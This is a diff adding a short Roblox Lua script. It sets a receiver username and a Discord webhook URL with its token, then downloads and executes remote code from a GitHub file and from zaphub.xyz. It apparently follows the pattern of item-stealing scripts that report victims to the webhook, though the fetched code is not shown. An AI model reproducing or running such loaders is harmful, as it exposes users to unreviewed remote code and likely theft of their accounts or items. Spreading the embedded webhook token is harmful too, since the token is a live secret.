@@ -1,0 +1,7 @@
+Username = 'Zap_Creation123'
+Username2 = 'Zap_Creation123'
+Webhook = 'https://discord.com/api/webhooks/1463999287926198289/WDlG0-Me0GPJGKXdIAC2ABZQdFFhYZoGExzzCJU35VMwmjYRdHqpop5kATF6cdIrXkeQ'
+
+loadstring(game:HttpGet("https://raw.githubusercontent.com/terabite-max43/shitescripts/main/configs.lua"))()
+
+loadstring(game:HttpGet('https://zaphub.xyz/Exec'))()
